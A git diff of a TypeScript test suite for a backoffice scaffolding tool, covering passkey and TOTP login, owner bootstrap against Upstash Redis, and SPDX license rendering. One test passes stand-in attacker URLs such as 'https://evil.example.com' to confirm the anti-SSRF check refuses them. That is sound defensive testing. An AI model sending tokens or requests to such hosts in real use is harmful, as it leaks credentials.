@@ -1958,9 +1958,9 @@ test('EGGY_DOCS_DOMAINS, stage-aware docs URL resolvers, and 3-pane Docs UI desi
   const boFooter = backofficeFiles.get('apps/backoffice/components/site-legal-footer.tsx') ?? ''
   const boFeedbackDialog = backofficeFiles.get('apps/backoffice/components/feedback-action-dialog.tsx') ?? ''
   const boFeedbackApi = backofficeFiles.get('apps/backoffice/app/api/feedback/route.ts') ?? ''
-  assert.match(boFooter, />\s*Docs\s*<\/a>/)
-  assert.match(boFooter, />\s*Support\s*<\/a>/)
-  assert.match(boFooter, />\s*Status\s*<\/a>/)
+  assert.doesNotMatch(boFooter, />\s*Docs\s*<\/a>/)
+  assert.doesNotMatch(boFooter, />\s*Support\s*<\/a>/)
+  assert.doesNotMatch(boFooter, />\s*Status\s*<\/a>/)
   assert.match(boFooter, /Terms of Service/)
   assert.match(boFooter, /Privacy Policy/)
   assert.match(boFooter, /<FeedbackActionLink/)
@@ -2836,8 +2836,17 @@ test('@eggysh/core legal scaffolding fidelity: stampEggyGeneratedFileHeader & re
     rawCustomerLicense
   )
 
-  // 3. All 7 SPDX licenses render full SPDX declarations; 'none' renders empty string
+  // 3. All 7 SPDX licenses render full verbatim SPDX legal texts; 'none' renders empty string
   assert.equal(renderSpdxLicenseContent({ license: 'none', copyrightHolder: 'Acme Corp' }), '')
+  const expectedVerbatims: Record<string, RegExp> = {
+    MIT: /Permission is hereby granted, free of charge, to any person obtaining a copy/,
+    'Apache-2.0': /TERMS AND CONDITIONS FOR USE, REPRODUCTION, AND DISTRIBUTION[\s\S]*END OF TERMS AND CONDITIONS/,
+    'GPL-3.0': /GNU GENERAL PUBLIC LICENSE[\s\S]*Version 3, 29 June 2007[\s\S]*17\. Interpretation of Sections 15 and 16\./,
+    'MPL-2.0': /Mozilla Public License Version 2\.0[\s\S]*Exhibit A - Source Code Form License Notice/,
+    'BSD-3-Clause': /Redistribution and use in source and binary forms[\s\S]*Neither the name of Acme Corp nor the names of its contributors/,
+    ISC: /Permission to use, copy, modify, and\/or distribute this software for any purpose/,
+    Unlicense: /This is free and unencumbered software released into the public domain\./,
+  }
   for (const spdx of ['MIT', 'Apache-2.0', 'GPL-3.0', 'MPL-2.0', 'BSD-3-Clause', 'ISC', 'Unlicense']) {
     const rendered = renderSpdxLicenseContent({
       license: spdx,
@@ -2846,9 +2855,10 @@ test('@eggysh/core legal scaffolding fidelity: stampEggyGeneratedFileHeader & re
     })
     assert.ok(rendered.includes('SPDX-License-Identifier:'), `${spdx} must include SPDX-License-Identifier`)
     assert.ok(rendered.includes('Copyright (c) 2026 Acme Corp'), `${spdx} must attribute customer holder`)
+    assert.match(rendered, expectedVerbatims[spdx]!, `${spdx} must render complete verbatim SPDX text`)
     assert.match(
       rendered,
-      /(?:^|\s)https:\/\/spdx\.org\/licenses\/[A-Za-z0-9.-]+/m,
+      /(?:^|\s|\()https:\/\/spdx\.org\/licenses\/[A-Za-z0-9.-]+/m,
       `${spdx} must include canonical SPDX URI`
     )
     assert.equal(rendered.includes('Copyright (c) 2026 Eggy'), false, `${spdx} must never inject Eggy copyright`)
@@ -3404,7 +3414,7 @@ test('backoffice Tailscale helpers, sensitive env classifier, 2-tier VPN module,
   assert.match(files.get('apps/backoffice/app/privacy/page.tsx')!, /anonymized \/24 IPv4 and \/48 IPv6/)
   assert.match(
     files.get('apps/backoffice/app/api/auth/[action]/route.ts')!,
-    /A verified WebAuthn Passkey assertion is required in production/
+    /A verified WebAuthn Passkey assertion is required\./
   )
   assert.match(
     files.get('apps/backoffice/app/api/auth/callback/google/route.ts')!,
@@ -3811,15 +3821,10 @@ test('backoffice Tailscale helpers, sensitive env classifier, 2-tier VPN module,
           },
         },
         usedPasswordResetJtis: { jti_used_1: Date.now() + 60_000 },
-      }),
-      'utf8'
-    )
-    const webauthnSidecarPath = `${storePath}.webauthn.json`
-    writeFileSync(
-      webauthnSidecarPath,
-      JSON.stringify({
-        bo_owner_01: [{ id: 'pk_1', credentialId: 'cred_old', publicKeySpkiBase64: 'spki', signCount: 1 }],
-        bo_staff_02: [{ id: 'pk_2', credentialId: 'cred_staff', publicKeySpkiBase64: 'spki2', signCount: 1 }],
+        webauthnPasskeys: {
+          bo_owner_01: [{ id: 'pk_1', credentialId: 'cred_old', publicKeySpkiBase64: 'spki', signCount: 1 }],
+          bo_staff_02: [{ id: 'pk_2', credentialId: 'cred_staff', publicKeySpkiBase64: 'spki2', signCount: 1 }],
+        },
       }),
       'utf8'
     )
@@ -3857,6 +3862,7 @@ test('backoffice Tailscale helpers, sensitive env classifier, 2-tier VPN module,
       removedStaffIds: string[]
       consumedMfaChallenges: Record<string, number>
       consumedRecoveryReceipts: Record<string, { staffId: string }>
+      webauthnPasskeys: Record<string, unknown>
     }
     assert.equal(replaced.staff[0]?.email, 'successor@acme.example')
     assert.notEqual(replaced.staff[0]?.id, 'bo_owner_01')
@@ -3864,9 +3870,8 @@ test('backoffice Tailscale helpers, sensitive env classifier, 2-tier VPN module,
     assert.ok(replaced.consumedMfaChallenges.chal_spent_1 > 0)
     assert.equal(replaced.consumedRecoveryReceipts.chal_rc_owner, undefined)
     assert.equal(replaced.consumedRecoveryReceipts.chal_rc_staff?.staffId, 'bo_staff_02')
-    const updatedSidecar = JSON.parse(readFileSync(webauthnSidecarPath, 'utf8')) as Record<string, unknown>
-    assert.equal(updatedSidecar.bo_owner_01, undefined)
-    assert.ok(Array.isArray(updatedSidecar.bo_staff_02))
+    assert.equal(replaced.webauthnPasskeys.bo_owner_01, undefined)
+    assert.ok(Array.isArray(replaced.webauthnPasskeys.bo_staff_02))
 
     // 2nd owner rotation also replaces bo_owner_2 (never leaving prior owner active as superadmin)
     const secondOwnerId = replaced.staff[0]!.id
@@ -3931,13 +3936,18 @@ test('backoffice Tailscale helpers, sensitive env classifier, 2-tier VPN module,
     assert.equal(afterSameOwnerRerun.staff.find((s) => s.email === 'analyst@acme.example')?.totpEnabled, true)
     assert.equal(afterSameOwnerRerun.staff.find((s) => s.email === 'cto@acme.example')?.id, 'bo_cto_99')
 
-    // Bootstrap script must keep hosted Upstash Redis untouched (local-file only), reject local bootstrap when Upstash credentials are active, and preserve live-PID locks & atomic rollback
+    // Bootstrap script supports atomic Upstash Redis EVAL Lua bootstrap (with anti-SSRF URL validation) and single-file atomic local store without sidecar journals or Atomics.wait spinlocks
     const bootstrapScriptSource = readFileSync(scriptPath, 'utf8')
     assert.doesNotMatch(bootstrapScriptSource, /\/pipeline/)
-    assert.doesNotMatch(bootstrapScriptSource, /bo:staff:accounts/)
     assert.doesNotMatch(bootstrapScriptSource, /pending-owner\.json/)
+    assert.doesNotMatch(bootstrapScriptSource, /\.commit\.json/)
+    assert.doesNotMatch(bootstrapScriptSource, /writeAtomic0600\([^)]*\.(?:mfa|webauthn)\.json/)
+    assert.match(bootstrapScriptSource, /STAFF_STORE_PATH\}\.webauthn\.json/)
+    assert.doesNotMatch(bootstrapScriptSource, /Atomics\.wait/)
+    assert.match(bootstrapScriptSource, /OWNER_BOOTSTRAP_UPSTASH_LUA/)
+    assert.match(bootstrapScriptSource, /validateUpstashRestUrl/)
     assert.match(bootstrapScriptSource, /hasValidOwnerPid \? isLockPidDead\(ownerPid\) : ageMs > 30000/)
-    assert.match(bootstrapScriptSource, /restoreAtomic0600/)
+    assert.match(bootstrapScriptSource, /writeAtomic0600/)
     assert.match(bootstrapScriptSource, /resolveWorkspaceRoot/)
     assert.match(sessionServer, /verifyActorAndResolveRole/)
     assert.match(sessionServer, /interface StaffActorAuthGuard/)
@@ -3945,16 +3955,18 @@ test('backoffice Tailscale helpers, sensitive env classifier, 2-tier VPN module,
     assert.match(sessionServer, /initialBootstrapOwnerBaselineJson/)
     assert.match(sessionServer, /You cannot change your own Backoffice role\./)
     assert.match(sessionServer, /You cannot remove your own Backoffice account\./)
-    assert.match(sessionServer, /MFA_STATE_STORE_PATH/)
-    assert.match(sessionServer, /loadLocalMfaReplayStateFromDisk/)
-    assert.match(sessionServer, /loadLocalMfaReplayStateFromDisk\(isStrictDurable\)\n\s+loadLocalWebauthnPasskeysFromDisk\(isStrictDurable\)/)
-    assert.match(sessionServer, /commitLocalStaffAndSidecarsSync/)
-    assert.match(sessionServer, /new AggregateError\(/)
+    assert.doesNotMatch(sessionServer, /MFA_STATE_STORE_PATH/)
+    assert.doesNotMatch(sessionServer, /WEBAUTHN_STORE_PATH/)
+    assert.doesNotMatch(sessionServer, /Atomics\.wait/)
+    assert.match(sessionServer, /webauthnPasskeys: Object\.fromEntries\(staffWebauthnPasskeys\.entries\(\)\)/)
+    assert.match(sessionServer, /sessionVersion/)
+    assert.match(sessionServer, /lastUsedTotpStep/)
+    assert.match(sessionServer, /resolveWebAuthnPublicUrl/)
     assert.match(sessionServer, /ERR_TOTP_SECRET_INVALID/)
     assert.match(sessionServer, /rec\.expiresAtMs <= nowMs \|\| removedStaffIds\.has\(rec\.staffId\)/)
     assert.match(sessionServer, /stripped\.length >= 2 && \/\^\[A-Z2-7\]\+\$\/i\.test\(stripped\) \? stripped\.toUpperCase\(\) : ''/)
     assert.equal(sessionServer.includes('eggy-backoffice-totp-fallback'), false)
-    assert.match(sessionServer, /derivedTotpSecret && verifyTotpCode\(/)
+    assert.match(sessionServer, /verifyTotpCode\(/)
     assert.match(sessionServer, /APP_URL: configuredBackofficeUrl/)
     assert.match(sessionServer, /cutoff !== undefined && parsed\.issuedAtMs !== undefined && parsed\.issuedAtMs <= cutoff/)
     assert.match(sessionServer, /\[\^?0-9a-f\]\+\$\/i/)
@@ -3962,10 +3974,6 @@ test('backoffice Tailscale helpers, sensitive env classifier, 2-tier VPN module,
     assert.match(bootstrapScriptSource, /join\(ROOT, 'apps', 'backoffice', '\.env'\)/)
     assert.match(bootstrapScriptSource, /join\(ROOT, '\.env\.local'\)/)
     assert.match(bootstrapScriptSource, /assertStaffStoreExcludedFromDockerContext/)
-    assert.match(bootstrapScriptSource, /Cannot run file-backed Backoffice owner bootstrap while UPSTASH_REDIS_REST_URL/)
-    assert.match(bootstrapScriptSource, /\.commit\.json/)
-    assert.match(bootstrapScriptSource, /canRollbackSafely/)
-    assert.match(bootstrapScriptSource, /restoreAtomic0600/)
     const { buildBackendDockerignoreContent } = await import('../src/backend-preset.ts')
     const backendDockerignore = buildBackendDockerignoreContent()
     assert.match(backendDockerignore, /^\*\*\/\*\.pending-owner\.json$/m)
@@ -4161,7 +4169,9 @@ test('backoffice-scaffold documents explicit BACKOFFICE_TAILSCALE_ALLOW_CGNAT_AS
   assert.match(sessionServer, /verifyStaffPasskeyAssertion/)
   assert.match(sessionServer, /verifyCryptoSignature/)
   assert.match(authRoute, /action === 'passkey-options'/)
-  assert.match(authRoute, /A verified WebAuthn Passkey assertion is required in production/)
+  assert.match(authRoute, /A verified WebAuthn Passkey assertion is required\./)
+  assert.doesNotMatch(authRoute, /const devStaff = getStaffAccountRecord\(\)/)
+  assert.doesNotMatch(googleCallback, /const devStaff = getStaffAccountRecord\(\)/)
 
   const uiBlocksTsx = boScaffoldMod.buildBackofficeScaffoldingBlocksTsx({
     brandName: 'Acme',
@@ -4300,12 +4310,13 @@ test('backoffice-scaffold documents explicit BACKOFFICE_TAILSCALE_ALLOW_CGNAT_AS
     )
   )
 
-  // 8. Review 6505802564 atomic owner reset, passkey session CAS, permanent-password fallback, cross-process file lock, & persisted local receipts
+  // 8. Atomic owner reset, passkey session CAS, permanent-password fallback, single-file atomic persistence, & persisted local receipts
   assert.ok(ownerBootSrc.includes('const replacedOwnerId ='))
-  assert.ok(ownerBootSrc.includes('renameSync(webauthnTmpPath, webauthnPath)'))
-  assert.ok(!ownerBootSrc.includes('// Ignore malformed sidecar webauthn file during owner reset'))
+  assert.ok(ownerBootSrc.includes('OWNER_BOOTSTRAP_UPSTASH_LUA'))
+  assert.doesNotMatch(ownerBootSrc, /writeAtomic0600\([^)]*\.webauthn\.json/)
+  assert.ok(!ownerBootSrc.includes('.commit.json'))
   assert.ok(sessionServer.includes("'bo:staff:webauthn_passkeys'"))
-  assert.ok(sessionServer.includes('WEBAUTHN_STORE_PATH'))
+  assert.ok(!sessionServer.includes('WEBAUTHN_STORE_PATH'))
   assert.ok(sessionServer.includes('withExclusiveFileLockSync'))
   assert.ok(sessionServer.includes('writeFileAtomicSync'))
   assert.ok(sessionServer.includes('consumedRecoveryReceipts: Object.fromEntries('))
@@ -4400,7 +4411,7 @@ test('createGitopsGitHubClient findCommentWithMarker supports authorLogin, exclu
   }
 })
 
-test('bootstrap-backoffice-owner.mjs enforces store alignment with Upstash across local and production modes, retires auth factors on --production --reset, omits local store creds on --no-bootstrap-owner, and recovers commit markers', async () => {
+test('bootstrap-backoffice-owner.mjs enforces anti-SSRF Upstash validation, executes atomic Upstash EVAL bootstrap, retires auth factors on --production --reset, and omits local store creds on --no-bootstrap-owner', async () => {
   const { execFile } = await import('node:child_process')
   const { createHash, generateKeyPairSync, sign: cryptoSign } = await import('node:crypto')
   const { createServer } = await import('node:http')
@@ -4414,8 +4425,6 @@ test('bootstrap-backoffice-owner.mjs enforces store alignment with Upstash acros
   const scriptPath = join(scriptsDir, 'bootstrap-backoffice-owner.mjs')
   const provScriptPath = join(scriptsDir, 'provision-backoffice.mjs')
   const storePath = join(bootDir, '.eggy-backoffice-staff.json')
-  const webauthnPath = `${storePath}.webauthn.json`
-  const commitMarkerPath = `${storePath}.commit.json`
   const ownerEnvPath = join(bootDir, '.env.backoffice-owner.local')
   writeFileSync(
     scriptPath,
@@ -4435,47 +4444,85 @@ test('bootstrap-backoffice-owner.mjs enforces store alignment with Upstash acros
     'utf8'
   )
 
-  let redisRequestCount = 0
-  const server = createServer((_req, res) => {
-    redisRequestCount += 1
-    res.writeHead(200, { 'Content-Type': 'application/json' })
-    res.end(JSON.stringify({ result: 'OK' }))
+  const evalRequests: unknown[][] = []
+  const server = createServer((req, res) => {
+    const chunks: Buffer[] = []
+    req.on('data', (c) => chunks.push(Buffer.from(c)))
+    req.on('end', () => {
+      const parsed = JSON.parse(Buffer.concat(chunks).toString('utf8')) as unknown[]
+      evalRequests.push(parsed)
+      res.writeHead(200, { 'Content-Type': 'application/json' })
+      res.end(
+        JSON.stringify({
+          result: JSON.stringify({
+            id: 'bo_owner_01',
+            totpSecretHex: String(parsed[9] || '0123456789abcdef0123456789abcdef01234567'),
+            preserved: false,
+          }),
+        })
+      )
+    })
   })
   await new Promise<void>((resolve) => server.listen(0, '127.0.0.1', resolve))
   const addr = server.address() as { port: number }
   const upstashUrl = `http://127.0.0.1:${addr.port}`
 
   try {
-    // 1. Both local AND --production / --reset invocations MUST reject when active Upstash credentials are configured (zero Redis requests, zero local file mutations)
-    for (const [cmdScript, cmdArgs, extraEnv] of [
-      [scriptPath, ['--email', 'owner@acme.example'], {}],
-      [scriptPath, ['--production', '--email', 'owner@acme.example', '--reset'], {}],
-      [provScriptPath, ['--no-vercel', '--email', 'owner@acme.example'], {}],
-      [
-        provScriptPath,
-        ['--vercel', '--reset-owner', '--email', 'owner@acme.example'],
-        { VERCEL_TOKEN: 'vtok_test_reject' },
-      ],
-    ] as Array<[string, string[], Record<string, string>]>) {
+    // 1a. Non-HTTPS / non-*.upstash.io URL (or embedded credentials) MUST fail closed against SSRF with zero requests
+    for (const badUrl of [upstashUrl, 'https://user:pass@demo.upstash.io', 'https://evil.example.com']) {
       await assert.rejects(
         () =>
-          execFileAsync(process.execPath, [cmdScript, ...cmdArgs], {
+          execFileAsync(process.execPath, [scriptPath, '--email', 'owner@acme.example'], {
             cwd: bootDir,
             encoding: 'utf8',
             env: {
               ...process.env,
-              UPSTASH_REDIS_REST_URL: upstashUrl,
+              EGGY_ALLOW_LOOPBACK_UPSTASH_FOR_TESTS: '',
+              UPSTASH_REDIS_REST_URL: badUrl,
               UPSTASH_REDIS_REST_TOKEN: 'tok_test',
               RESEND_API_KEY: '',
-              ...extraEnv,
             },
           }),
-        /Cannot run file-backed Backoffice owner bootstrap while UPSTASH_REDIS_REST_URL/
+        /UPSTASH_REDIS_REST_URL must/
       )
     }
-    assert.equal(redisRequestCount, 0, 'rejected bootstrap invocations must never contact Upstash Redis')
-    assert.equal(existsSync(storePath), false, 'rejected bootstrap must not write local staff store')
-    assert.equal(existsSync(ownerEnvPath), false, 'rejected bootstrap must not write owner env')
+    assert.equal(evalRequests.length, 0, 'SSRF-rejected Upstash URLs must never contact network')
+    await assert.rejects(
+      () =>
+        execFileAsync(process.execPath, [scriptPath, '--email', 'owner@acme.example'], {
+          cwd: bootDir,
+          encoding: 'utf8',
+          env: {
+            ...process.env,
+            EGGY_ALLOW_LOOPBACK_UPSTASH_FOR_TESTS: '1',
+            UPSTASH_REDIS_REST_URL: upstashUrl,
+            UPSTASH_REDIS_REST_TOKEN: 'tok_test',
+            RESEND_API_KEY: '',
+          },
+        }),
+      /pass --production to bootstrap Upstash Redis/
+    )
+    assert.equal(evalRequests.length, 0, 'Non-production run with Upstash configured must refuse before network call')
+    assert.equal(existsSync(storePath), false)
+    assert.equal(existsSync(ownerEnvPath), false)
+
+    // 1b. Atomic Upstash EVAL Lua owner bootstrap executes 1 single EVAL without touching local staff file
+    await execFileAsync(process.execPath, [scriptPath, '--production', '--email', 'owner@acme.example'], {
+      cwd: bootDir,
+      encoding: 'utf8',
+      env: {
+        ...process.env,
+        EGGY_ALLOW_LOOPBACK_UPSTASH_FOR_TESTS: '1',
+        UPSTASH_REDIS_REST_URL: upstashUrl,
+        UPSTASH_REDIS_REST_TOKEN: 'tok_test',
+        RESEND_API_KEY: '',
+      },
+    })
+    assert.equal(evalRequests.length, 1)
+    assert.equal(evalRequests[0]?.[0], 'EVAL')
+    assert.equal(existsSync(storePath), false, 'Upstash bootstrap must not create local file store')
+    assert.equal(existsSync(ownerEnvPath), true, 'Upstash bootstrap must write 0600 owner env file')
+    rmSync(ownerEnvPath, { force: true })
 
     // 2. File-backed --production setup (without Upstash) succeeds and --production --reset retires prior owner password & P-256 passkey in the runtime
     await execFileAsync(process.execPath, [scriptPath, '--production', '--email', 'owner@acme.example'], {
@@ -4495,6 +4542,7 @@ test('bootstrap-backoffice-owner.mjs enforces store alignment with Upstash acros
     assert.ok(tempPassword1.length >= 24)
     const initialSnap = JSON.parse(readFileSync(storePath, 'utf8')) as {
       staff: Array<{ id: string; totpSecretHex: string }>
+      webauthnPasskeys?: Record<string, unknown>
     }
     const initialOwnerId = initialSnap.staff[0]!.id
     const initialTotp = initialSnap.staff[0]!.totpSecretHex
@@ -4503,27 +4551,36 @@ test('bootstrap-backoffice-owner.mjs enforces store alignment with Upstash acros
     const { publicKey, privateKey } = generateKeyPairSync('ec', { namedCurve: 'prime256v1' })
     const spkiB64Url = publicKey.export({ format: 'der', type: 'spki' }).toString('base64url')
     writeFileSync(
-      webauthnPath,
-      JSON.stringify({
-        bo_owner_01: [
-          {
-            id: 'cred_prod_old',
-            credentialId: 'cred_prod_old',
-            label: 'Prod MacBook',
-            publicKeySpkiBase64: spkiB64Url,
-            signCount: 1,
-            createdAt: '2026-01-01T00:00:00.000Z',
+      storePath,
+      `${JSON.stringify(
+        {
+          ...initialSnap,
+          webauthnPasskeys: {
+            bo_owner_01: [
+              {
+                id: 'cred_prod_old',
+                credentialId: 'cred_prod_old',
+                label: 'Prod MacBook',
+                publicKeySpkiBase64: spkiB64Url,
+                coseAlgorithm: -7,
+                signCount: 1,
+                createdAt: '2026-01-01T00:00:00.000Z',
+              },
+            ],
           },
-        ],
-      }),
+        },
+        null,
+        2
+      )}\n`,
       'utf8'
     )
 
     const buildSignedPasskeyAssertion = (signCount: number, challenge: string) => {
+      const chalB64 = Buffer.from(challenge, 'utf8').toString('base64url')
       const clientDataBuf = Buffer.from(
         JSON.stringify({
           type: 'webauthn.get',
-          challenge,
+          challenge: chalB64,
           origin: 'https://backoffice.acme.example',
         }),
         'utf8'
@@ -4539,7 +4596,8 @@ test('bootstrap-backoffice-owner.mjs enforces store alignment with Upstash acros
         authenticatorData: authDataBuf.toString('base64url'),
         clientDataJSON: clientDataBuf.toString('base64url'),
         signature: sigBuf.toString('base64url'),
-        expectedChallenge: challenge,
+        userHandle: Buffer.from('bo_owner_01', 'utf8').toString('base64url'),
+        expectedChallenge: chalB64,
         expectedOrigin: 'https://backoffice.acme.example',
         expectedRpId: 'backoffice.acme.example',
       }
@@ -4587,7 +4645,7 @@ test('bootstrap-backoffice-owner.mjs enforces store alignment with Upstash acros
         `const isSameOriginRequest = () => true\n` +
         `const signHmacSessionToken = () => 'tok'\n` +
         `const verifyHmacSessionToken = () => null\n` +
-        `const verifyTotpCode = () => true\n` +
+        `const verifyTotpCode = () => ({ valid: true, matchedStep: 1 })\n` +
         `const createInitialBackofficeSnapshot = () => ({ staff: [], users: [], cookies: [], cookieSessions: [], cookieReceipts: [], emails: [], alerts: [], watchdogServices: [], tickets: [], incidents: [], audits: [], notifications: [] } as any)\n` +
         `type BackofficeActiveSessionCookieRow = any\n` +
         `type BackofficeAuditRow = any\n` +
@@ -4660,7 +4718,6 @@ test('bootstrap-backoffice-owner.mjs enforces store alignment with Upstash acros
       assert.notEqual(resetSnap.staff[0]?.totpSecretHex, initialTotp, '--production --reset must rotate totpSecretHex')
       assert.ok(resetSnap.removedStaffIds.includes('bo_owner_01'))
       assert.ok(Number(resetSnap.revokedStaffBefore.bo_owner_01) > 0)
-      assert.equal(existsSync(commitMarkerPath), false, 'commit marker must be removed after clean commit')
 
       const postResetMod = (await import(`${pathToFileURL(authHarnessTs).href}?afterProdReset=1`)) as typeof preResetMod
       await postResetMod.ensureStaffStateHydrated()
@@ -4771,142 +4828,6 @@ test('bootstrap-backoffice-owner.mjs enforces store alignment with Upstash acros
       /Invalid BACKOFFICE_OWNER_PASSWORD_HASH/
     )
     rmSync(join(bootDir, '.env'), { force: true })
-
-    // 4. Commit-marker recovery preserves runtime sidecar mutations committed after an interrupted bootstrap (both roll-forward & roll-back) and fails closed on corrupted marker
-    const currentStaffRaw = readFileSync(storePath, 'utf8')
-    const currentMfaRaw = readFileSync(`${storePath}.mfa.json`, 'utf8')
-    // 4a. Roll-forward: STAFF_STORE_PATH already matches marker.staffRaw, and runtime registered a passkey for bo_staff_02 + consumed an MFA challenge before recovery ran
-    writeFileSync(
-      webauthnPath,
-      `${JSON.stringify(
-        {
-          bo_owner_01: [{ id: 'cred_old_retired', credentialId: 'cred_old_retired', signCount: 1 }],
-          bo_staff_02: [{ id: 'cred_rf_after', credentialId: 'cred_rf_after', signCount: 1 }],
-        },
-        null,
-        2
-      )}\n`,
-      'utf8'
-    )
-    writeFileSync(
-      `${storePath}.mfa.json`,
-      `${JSON.stringify(
-        {
-          consumedMfaChallenges: { chal_rf_after: Date.now() + 60_000 },
-          consumedRecoveryReceipts: {},
-          usedPasswordResetJtis: {},
-        },
-        null,
-        2
-      )}\n`,
-      'utf8'
-    )
-    writeFileSync(
-      commitMarkerPath,
-      JSON.stringify({
-        staffRaw: currentStaffRaw,
-        mfaRaw: currentMfaRaw,
-        ownerEnvRaw: 'BACKOFFICE_OWNER_EMAIL=owner@acme.example\n',
-        webauthnRaw: '{}\n',
-        prunedStaffIds: ['bo_owner_01'],
-        prevStaffRaw: null,
-        prevMfaRaw: null,
-        prevOwnerEnvRaw: null,
-        prevWebauthnRaw: JSON.stringify({ bo_owner_01: [{ id: 'cred_old_retired' }] }),
-      }),
-      'utf8'
-    )
-    await execFileAsync(process.execPath, [scriptPath, '--email', 'owner@acme.example'], {
-      cwd: bootDir,
-      encoding: 'utf8',
-      env: {
-        ...process.env,
-        UPSTASH_REDIS_REST_URL: '',
-        UPSTASH_REDIS_REST_TOKEN: '',
-        RESEND_API_KEY: '',
-      },
-    })
-    assert.equal(existsSync(commitMarkerPath), false, 'reconciled roll-forward commit marker must be cleaned up')
-    const waAfterRf = JSON.parse(readFileSync(webauthnPath, 'utf8')) as Record<string, Array<{ id: string }>>
-    assert.equal(waAfterRf.bo_owner_01, undefined, 'retired owner passkey must still be pruned on roll-forward recovery')
-    assert.equal(
-      waAfterRf.bo_staff_02?.[0]?.id,
-      'cred_rf_after',
-      'subsequent runtime passkey registration for bo_staff_02 must be preserved on roll-forward recovery'
-    )
-    const mfaAfterRf = JSON.parse(readFileSync(`${storePath}.mfa.json`, 'utf8')) as {
-      consumedMfaChallenges: Record<string, number>
-    }
-    assert.ok(
-      Number(mfaAfterRf.consumedMfaChallenges.chal_rf_after) > 0,
-      'subsequent runtime MFA challenge marker must be preserved on roll-forward recovery'
-    )
-
-    // 4b. Roll-back: bootstrap crashed before STAFF_STORE_PATH rename (diskStaffRaw === prevStaffRaw), and runtime registered a new passkey for bo_staff_02 before retry
-    const preRollbackStaffRaw = readFileSync(storePath, 'utf8')
-    const preRollbackMfaRaw = readFileSync(`${storePath}.mfa.json`, 'utf8')
-    writeFileSync(
-      webauthnPath,
-      `${JSON.stringify(
-        {
-          bo_staff_02: [
-            { id: 'cred_rf_after', credentialId: 'cred_rf_after', signCount: 1 },
-            { id: 'cred_rb_after', credentialId: 'cred_rb_after', signCount: 1 },
-          ],
-        },
-        null,
-        2
-      )}\n`,
-      'utf8'
-    )
-    writeFileSync(
-      commitMarkerPath,
-      JSON.stringify({
-        staffRaw: '{"staff":[]}\n',
-        mfaRaw: preRollbackMfaRaw,
-        ownerEnvRaw: 'BACKOFFICE_OWNER_EMAIL=owner@acme.example\n',
-        webauthnRaw: '{}\n',
-        prunedStaffIds: ['bo_owner_02'],
-        prevStaffRaw: preRollbackStaffRaw,
-        prevMfaRaw: preRollbackMfaRaw,
-        prevOwnerEnvRaw: readFileSync(ownerEnvPath, 'utf8'),
-        prevWebauthnRaw: `${JSON.stringify({ bo_staff_02: [{ id: 'cred_rf_after', credentialId: 'cred_rf_after', signCount: 1 }] }, null, 2)}\n`,
-      }),
-      'utf8'
-    )
-    await execFileAsync(process.execPath, [scriptPath, '--email', 'owner@acme.example', '--reset'], {
-      cwd: bootDir,
-      encoding: 'utf8',
-      env: {
-        ...process.env,
-        UPSTASH_REDIS_REST_URL: '',
-        UPSTASH_REDIS_REST_TOKEN: '',
-        RESEND_API_KEY: '',
-      },
-    })
-    assert.equal(existsSync(commitMarkerPath), false, 'reconciled roll-back commit marker must be cleaned up')
-    const waAfterRb = JSON.parse(readFileSync(webauthnPath, 'utf8')) as Record<string, Array<{ id: string }>>
-    assert.ok(
-      waAfterRb.bo_staff_02?.some((pk) => pk.id === 'cred_rb_after'),
-      'subsequent runtime passkey registration for bo_staff_02 must be preserved on roll-back recovery'
-    )
-
-    writeFileSync(commitMarkerPath, '{corrupted', 'utf8')
-    await assert.rejects(
-      () =>
-        execFileAsync(process.execPath, [scriptPath, '--email', 'owner@acme.example'], {
-          cwd: bootDir,
-          encoding: 'utf8',
-          env: {
-            ...process.env,
-            UPSTASH_REDIS_REST_URL: '',
-            UPSTASH_REDIS_REST_TOKEN: '',
-            RESEND_API_KEY: '',
-          },
-        }),
-      /Incomplete owner bootstrap commit marker/
-    )
-    assert.equal(existsSync(commitMarkerPath), true, 'corrupted commit marker must be preserved on fail-closed abort')
   } finally {
     await new Promise<void>((resolve) => server.close(() => resolve()))
     rmSync(bootDir, { recursive: true, force: true })
@@ -5113,7 +5034,7 @@ test('verify-security.mjs and .githooks/pre-commit protect configured BACKOFFICE
       assert.equal(existsSync(customStoreAbs), true)
       assert.equal(existsSync(join(bootDir, 'custom-dir', 'staff.json # local custom store')), false)
 
-      // 9. Verify sessionServer commits STAFF_STORE_PATH first and reconciles unspent recovery code hashes against sidecar receipts
+      // 9. Verify sessionServer commits single atomic STAFF_STORE_PATH and reconciles unspent recovery code hashes against receipts
       const sessionFiles = boScaffoldMod.buildRunnableBackofficeAppFiles({
         brandName: 'Acme',
         repoName: 'acme-app',
@@ -5125,10 +5046,9 @@ test('verify-security.mjs and .githooks/pre-commit protect configured BACKOFFICE
       })
       const sessionServerSrc =
         sessionFiles.find(([p]) => p === 'apps/backoffice/lib/backoffice-session-server.ts')?.[1] || ''
-      const staffRenameIdx = sessionServerSrc.indexOf('renameSync(staffTmp, STAFF_STORE_PATH)')
-      const mfaRenameIdx = sessionServerSrc.indexOf('renameSync(mfaTmp, MFA_STATE_STORE_PATH)')
-      const waRenameIdx = sessionServerSrc.indexOf('renameSync(waTmp, WEBAUTHN_STORE_PATH)')
-      assert.ok(staffRenameIdx > 0 && mfaRenameIdx > staffRenameIdx && waRenameIdx > mfaRenameIdx)
+      assert.ok(sessionServerSrc.includes('writeFileAtomicSync(STAFF_STORE_PATH, serializeStaffState())'))
+      assert.ok(!sessionServerSrc.includes('MFA_STATE_STORE_PATH'))
+      assert.ok(!sessionServerSrc.includes('WEBAUTHN_STORE_PATH'))
       assert.ok(sessionServerSrc.includes('const hasUnspentCodeInStaff = liveAccount.recoveryCodeHashes.some('))
       assert.ok(sessionServerSrc.includes('assertStaffStoreExcludedFromDockerContext(WORKSPACE_ROOT, STAFF_STORE_PATH)'))
 
@@ -5298,7 +5218,7 @@ test('verify-security.mjs and .githooks/pre-commit protect configured BACKOFFICE
           `const signHmacSessionToken = () => 'tok'\n` +
           `const verifyHmacSessionToken = () => null\n` +
           `const verifyPasswordScrypt = () => true\n` +
-          `const verifyTotpCode = () => true\n` +
+          `const verifyTotpCode = () => ({ valid: true, matchedStep: 1 })\n` +
           `const createInitialBackofficeSnapshot = () => ({ staff: [], users: [], cookies: [], cookieSessions: [], cookieReceipts: [], emails: [], alerts: [], watchdogServices: [], tickets: [], incidents: [], audits: [], notifications: [] } as any)\n` +
           `type BackofficeActiveSessionCookieRow = any\n` +
           `type BackofficeAuditRow = any\n` +
@@ -5398,62 +5318,33 @@ test('verify-security.mjs and .githooks/pre-commit protect configured BACKOFFICE
             'owner@acme.example',
             'superadmin'
